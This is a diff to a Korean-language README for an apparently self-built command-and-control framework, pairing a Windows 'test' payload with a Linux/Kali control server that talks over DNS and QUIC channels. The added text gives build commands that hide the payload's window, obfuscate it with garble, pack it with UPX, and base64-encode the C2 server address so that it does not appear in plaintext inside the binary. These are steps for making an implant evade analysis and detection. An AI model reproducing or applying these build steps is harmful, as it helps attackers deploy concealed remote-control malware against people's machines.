@@ -23,15 +23,27 @@ Windows 실험용 payload와 Linux/Kali 제어 서버로 구성된 원격 관리
 - 실험용 Windows 설정 제어
 - UDP DNS 채널과 QUIC 채널을 통한 세션 통신
 - 세션별 AES-GCM 암호화
+- garble과 UPX를 이용한 payload 난독화
 
 ## 요구사항
 
 - Go `1.26.3` 이상
 - Linux/Kali 빌드 환경
 - Windows AMD64 테스트 VM
-- payload 압축이 필요한 경우 `upx`
+- payload 난독화에 `garble` (`go install mvdan.cc/garble@v0.17.0`)
+- payload 압축에 `upx`
 
 의존성은 `go.mod`에서 관리합니다.
+
+### garble 준비
+
+`garble`은 GOROOT가 모듈 캐시 안에 있으면 링커 패치를 만들지 못하고 실패합니다. `go env GOROOT`가 `go/pkg/mod/golang.org/toolchain@...`를 가리키면 툴체인을 캐시 밖으로 복사해 PATH 앞에 두세요.
+
+```bash
+cp -a "$(go env GOROOT)" ~/sdk/go1.26.3
+export PATH=~/sdk/go1.26.3/bin:"$(go env GOPATH)/bin":$PATH
+export GOTOOLCHAIN=local
+```
 
 ## 빌드
 
@@ -51,14 +63,28 @@ make server
 - `dist/test.exe`: Windows AMD64 payload
 - `dist/c2server`: Linux AMD64 서버
 
-`payload` 빌드는 `upx`를 사용해 `dist/test.exe`를 압축합니다. `upx`가 설치되어 있지 않으면 개별 Go 명령으로 압축 단계를 제외해 빌드할 수 있습니다.
+`payload` 빌드는 `garble`로 난독화한 뒤 `upx`로 압축합니다. 순서는 난독화 → 압축이며, `garble`의 `-literals`는 `-ldflags -X`로 주입한 문자열을 난독화하지 않아 C2 주소가 평문으로 남으므로 `SERVER` 값은 base64로 인코딩해 주입하고 payload가 실행 시 디코딩합니다.
+
+`garble`이 설치되어 있지 않으면 개별 Go 명령으로 난독화와 압축 단계를 제외해 빌드할 수 있습니다.
 
 ```bash
 mkdir -p dist
 GOOS=windows GOARCH=amd64 go build -trimpath \
-  -ldflags "-s -w -H windowsgui -X main.defaultServer=192.168.204.128" \
-  -o dist/test.exe ./payload
+-ldflags "-s -w -H windowsgui -X main.defaultServer=192.168.204.128" \
+-o dist/test.exe ./payload
 ```
+
+난독화만 직접 실행하려면 다음과 같습니다.
+
+```bash
+mkdir -p dist
+GOOS=windows GOARCH=amd64 garble -literals -tiny build -trimpath \
+-ldflags "-s -w -H windowsgui -X main.defaultServer=$(printf %s 192.168.204.128 | base64 -w0)" \
+-o dist/test.exe ./payload
+upx --best --lzma dist/test.exe
+```
+
+`-literals`는 문자열 상수를 모두 난독화하는 대신 압축 결과를 약 2.0MB에서 약 4.7MB로 키웁니다. 크기를 우선하려면 `GARBLE_FLAGS=-tiny`로 빌드하세요.
 
 ## 실행
 
